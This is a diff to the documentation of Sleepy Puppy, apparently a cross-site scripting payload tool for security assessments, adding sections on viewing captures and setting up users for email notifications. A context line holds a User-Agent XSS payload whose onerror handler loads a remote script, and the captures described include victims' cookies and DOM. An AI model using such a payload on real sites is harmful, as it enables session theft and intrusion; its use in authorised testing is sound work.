@@ -31,6 +31,36 @@ In order to get you started, Sleepy Puppy has a set of default Payloads you can 
 """Mozilla/5.0 (Windows NT 6.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.36 '"><img src=x onerror="var s=document.createElement('script');s.src='$1';document.getElementsByTagName('head')[0].appendChild(s);">"""
 ```
 
+## Captures
+Captures are where you can view all of the triggered cross-site scripting events.  
+
+###Viewing Captures###
+![Capture View](http://i.snag.gy/dv9aI.jpg "Capture View")
+After Sleepy Puppy collects a capture, you can view a table containing the captures.  We can see the URL, User Agent, Cookies, DOM, and a Screenshot associated with the capture.  
+
+You can examine the captured cookies by clicking "View Cookies":
+
+![Cookie View](http://i.snag.gy/mk4ad.jpg "Cookie View")
+
+As well as the DOM, which also hightlights where in the code your payload was executed:
+
+![DOM View](http://i.snag.gy/zticC.jpg "DOM View")
+
+*NOTE*: The DOM will not highlight dynamic payloads (payloads that change/rewrite the DOM before execution).  
+
+##Users##
+The User model allows you to specify email notifications for specific assessments.  A user can subscribe to notifications for multiple assessments.
+
+###User View###
+![User View](http://i.snag.gy/mG4wQ.jpg "User View")
+
+There are two users in this example that will receive notifications when a capture is received for a particular assessment(s).
+
+###Create User###
+![Create User](http://i.snag.gy/1q38H.jpg "Create User")
+
+Simply specify your email address and what assessments (if any) you would like to receive notifications for.  
+
 ## Admin
 
 Admin is where you can setup how user access to sleepy puppy. All users who are a member of the Admin model have the same permissions.
